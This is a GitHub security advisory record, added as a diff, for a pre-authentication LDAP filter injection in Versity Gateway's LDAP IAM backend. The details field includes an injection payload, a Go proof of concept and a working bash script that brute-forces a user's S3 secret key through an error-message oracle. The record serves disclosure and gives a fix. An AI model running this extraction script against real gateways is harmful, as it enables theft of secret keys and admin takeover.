@@ -1,0 +1,57 @@
+{
+  "id": "GHSA-h9jm-vfr6-ppcp",
+  "modified": "2026-12-07T23:00:03.617748200Z",
+  "published": "2026-12-07T22:48:48Z",
+  "aliases": [
+    "CVE-2026-64854"
+  ],
+  "summary": "Versity Gateway: Pre-auth LDAP filter injection via access-key-id allows blind extraction of user secret keys",
+  "details": "### Summary\n\nA pre-authentication LDAP filter injection in the LDAP IAM backend allows any unauthenticated network attacker to extract the S3 secret key of any LDAP-backed user (including admin-role users) via a blind boolean oracle, and subsequently authenticate to the gateway as that user with full privileges.\n\n### Details\n\nWhen versitygw is configured with the LDAP IAM backend (`--iam-ldap-*` flags), `LdapIAMService.buildSearchFilter()` interpolates the request's access-key-id directly into an LDAP search filter with no escaping:\n\n```go\n// auth/iam_ldap.go (buildSearchFilter)\nsearchFilter.WriteString(fmt.Sprintf(\"(%v=%v)\", ld.accessAtr, access))\n...\nreturn fmt.Sprintf(\"(\u0026%v)\", searchFilter.String())\n```\nhttps://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L159-L168\n\n`ldap.EscapeFilter()` is never called anywhere in the codebase.\n\nThe `access` value is taken from the incoming request **before** any signature is verified, on three independent code paths:\n\n| Path | Source of `access` | Lookup before signature check |\n|---|---|---|\n| Presigned URL | `ctx.Query(\"X-Amz-Credential\")` → [`ParsePresignedURIParts` → `ParseCredentials`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/presign-auth-reader.go#L118) | [`presign-auth.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/presign-auth.go#L59), 19 lines before `CheckPresignedSignature` |\n| Browser POST | form field `x-amz-credential` → `ParseCredentials` | [`object-post-auth.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/object-post-auth.go#L167), before `SignPostPolicy` comparison |\n| `Authorization` header | `Credential=` → `ParseCredentials` | [`authentication.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/authentication.go#L92) |\n\n[`ParseCredentials()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/auth-reader.go#L215-L235) only `strings.Split`s on `/` and validates the date/service/terminal components — **the access-key-id component (`creds[0]`) is accepted with no character-set restriction**. On the presigned-URL and POST-form paths the access string may therefore contain `(`, `)`, `=`, `*`, `\u0026`, `|`, `!`. (The `Authorization`-header path strips `=` during header parsing, which blocks full sub-filter injection there but still permits `*` for wildcard user enumeration.)\n\n`getAccount()` falls through to [`LdapIAMService.GetUserAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L170-L209), which calls `buildSearchFilter(access)` and passes the result straight to `ldap.Conn.Search()`. The optional `IAMCache` wrapper keys on the raw access string, so each distinct injection payload is a guaranteed cache miss and reaches LDAP.\n\n**Boolean oracle.** `GetUserAccount` returns `ErrNoSuchUser` when the search yields 0 entries, which the middleware translates to HTTP error code `InvalidAccessKeyId`. When ≥1 entry matches, execution proceeds to signature verification and returns `SignatureDoesNotMatch`. These two distinct, attacker-observable responses form a textbook blind-injection oracle.\n\n**Exploitation.** With `accessAtr=uid` and `secretAtr=s3secret` (typical config), sending\n\n```\nX-Amz-Credential=admin)(s3secret=A*/20260622/us-east-1/s3/aws4_request\n```\n\nproduces the filter\n\n```\n(\u0026(objectClass=posixAccount)(uid=admin)(s3secret=A*))\n```\n\n— a syntactically valid 3-term `AND` that go-ldap compiles and the directory evaluates. By iterating the wildcard prefix (`A*`, `AB*`, `ABC*`, …) and observing `InvalidAccessKeyId` vs `SignatureDoesNotMatch`, an attacker recovers the full secret key character-by-character (≈ `len(secret) × charset` requests). The same technique extracts any other attribute readable by the gateway's bind DN, including `userPassword`.\n\n**Not affected:** the gateway root account configured via CLI flags (short-circuited by string equality before the LDAP lookup at both `accounts.getAccount` and `LdapIAMService.GetUserAccount`); the internal/IPA/Vault/S3 IAM backends.\n\n**Suggested fix:** wrap the user-controlled value with `ldap.EscapeFilter()`:\n\n```go\nsearchFilter.WriteString(fmt.Sprintf(\"(%v=%v)\", ld.accessAtr, ldap.EscapeFilter(access)))\n```\n\nand additionally reject access-key-ids containing characters outside the AWS access-key alphabet in `ParseCredentials` as defence-in-depth.\n\n### PoC\n\n**Demonstration that the unauthenticated input reaches LDAP as an injected sub-filter** (no live LDAP server required):\n\n```go\npackage main\n\nimport (\n        \"fmt\"\n        \"strings\"\n\n        ldap \"github.com/go-ldap/ldap/v3\"\n        \"github.com/versity/versitygw/s3api/utils\"\n        \"github.com/versity/versitygw/s3err\"\n)\n\n// Verbatim copy of the private LdapIAMService.buildSearchFilter logic\n// from auth/iam_ldap.go at commit aa52aa08d712.\nfunc buildSearchFilter(objClasses []string, accessAtr, access string) string {\n        var sb strings.Builder\n        for _, el := range objClasses {\n                sb.WriteString(fmt.Sprintf(\"(objectClass=%v)\", el))\n        }\n        if access != \"\" {\n                sb.WriteString(fmt.Sprintf(\"(%v=%v)\", accessAtr, access))\n        }\n        return fmt.Sprintf(\"(\u0026%v)\", sb.String())\n}\n\nfunc main() {\n        // Attacker-supplied X-Amz-Credential (presigned URL query param or POST form field).\n        injected := \"admin)(s3secret=A*\"\n        cred := injected + \"/20260622/us-east-1/s3/aws4_request\"\n\n        creds, err := utils.ParseCredentials(cred, s3err.QueryAuthErrors)\n        if err != nil {\n                panic(\"ParseCredentials rejected payload: \" + err.Error())\n        }\n        fmt.Printf(\"[1] ParseCredentials accepted access-key-id: %q\\n\", creds.Access)\n\n        filter := buildSearchFilter([]string{\"posixAccount\"}, \"uid\", creds.Access)\n        fmt.Printf(\"[2] LDAP filter sent to server:\\n    %s\\n\", filter)\n\n        pkt, err := ldap.CompileFilter(filter)\n        if err != nil {\n                panic(\"filter did not compile: \" + err.Error())\n        }\n        dec, _ := ldap.DecompileFilter(pkt)\n        fmt.Printf(\"[3] go-ldap parsed it as: %s  (%d ANDed terms)\\n\", dec, len(pkt.Children))\n        // 3 ANDed terms instead of the intended 2 → injection succeeded.\n}\n```\n\n```\n$ go mod init poc \u0026\u0026 go get github.com/versity/versitygw@aa52aa08d712 github.com/go-ldap/ldap/v3\n$ go run .\n[1] ParseCredentials accepted access-key-id: \"admin)(s3secret=A*\"\n[2] LDAP filter sent to server:\n    (\u0026(objectClass=posixAccount)(uid=admin)(s3secret=A*))\n[3] go-ldap parsed it as: (\u0026(objectClass=posixAccount)(uid=admin)(s3secret=A*))  (3 ANDed terms)\n```\n\n**End-to-end against a running gateway** (LDAP backend with `--iam-ldap-access-atr=uid --iam-ldap-secret-atr=s3secret`):\n\n```bash\nTARGET=http://gateway:7070\nUSER=admin\nSECATR=s3secret\nDATE=20260622; TS=${DATE}T000000Z; REGION=us-east-1\n\nprobe() {  # $1 = candidate prefix; prints HIT or MISS\n  AK=\"${USER})(${SECATR}=${1}*\"\n  CRED=\"${AK}/${DATE}/${REGION}/s3/aws4_request\"\n  body=$(curl -s -G \"${TARGET}/anybucket\" \\\n    --data-urlencode \"X-Amz-Algorithm=AWS4-HMAC-SHA256\" \\\n    --data-urlencode \"X-Amz-Credential=${CRED}\" \\\n    --data-urlencode \"X-Amz-Date=${TS}\" \\\n    --data-urlencode \"X-Amz-Expires=86400\" \\\n    --data-urlencode \"X-Amz-SignedHeaders=host\" \\\n    --data-urlencode \"X-Amz-Signature=0000000000000000000000000000000000000000000000000000000000000000\")\n  case \"$body\" in\n    *SignatureDoesNotMatch*) echo HIT  ;;  # ≥1 LDAP entry matched → prefix correct\n    *InvalidAccessKeyId*)    echo MISS ;;  # 0 entries → prefix wrong\n    *) echo \"?? $body\" ;;\n  esac\n}\n\n# Character-by-character extraction of the user's secret key:\nCHARSET='ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'\nsecret=\"\"\nwhile :; do\n  hit=\"\"\n  for c in $(echo \"$CHARSET\" | fold -w1); do\n    [ \"$(probe \"${secret}${c}\")\" = HIT ] \u0026\u0026 { hit=$c; break; }\n  done\n  [ -z \"$hit\" ] \u0026\u0026 break\n  secret=\"${secret}${hit}\"; echo \"recovered so far: $secret\"\ndone\necho \"SECRET KEY for ${USER}: ${secret}\"\n```\n\nThe recovered secret can then be used with any standard S3 client (`aws s3 --endpoint-url …`) to authenticate as the victim.\n\n### Impact\n\nAny deployment of versitygw that uses the LDAP IAM backend (`--iam-ldap-url`, `--iam-ldap-access-atr`, etc.) is affected. An attacker with nothing more than network reachability to the gateway's S3 endpoint can:\n\n1. Enumerate all LDAP-backed access-key-ids via wildcard probes.\n2. Extract the plaintext S3 secret key (and any other LDAP attribute readable by the gateway's bind DN, e.g. `userPassword`) of any such user.\n3. Authenticate as that user. If any LDAP-backed user has `Role: admin`, this yields complete read/write/delete control over every bucket and object served by the gateway, plus the admin IAM API.\n\nThe CLI-configured gateway root account (`--root-access`/`--root-secret`) is **not** extractable via this vector because it is matched by string equality before the LDAP lookup. Deployments using the internal, IPA, Vault, or S3 IAM backends are not affected.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "Go",
+        "name": "github.com/versity/versitygw",
+        "purl": "pkg:golang/github.com/versity/versitygw"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.7.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-h9jm-vfr6-ppcp/GHSA-h9jm-vfr6-ppcp.json"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/versity/versitygw/security/advisories/GHSA-h9jm-vfr6-ppcp"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-64854"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/versity/versitygw/commit/9ac52cd5c7fe210db5d2323f7cff65d3c76c9f6e"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/versity/versitygw"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/versity/versitygw/releases/tag/v1.7.0"
+    }
+  ]
+}
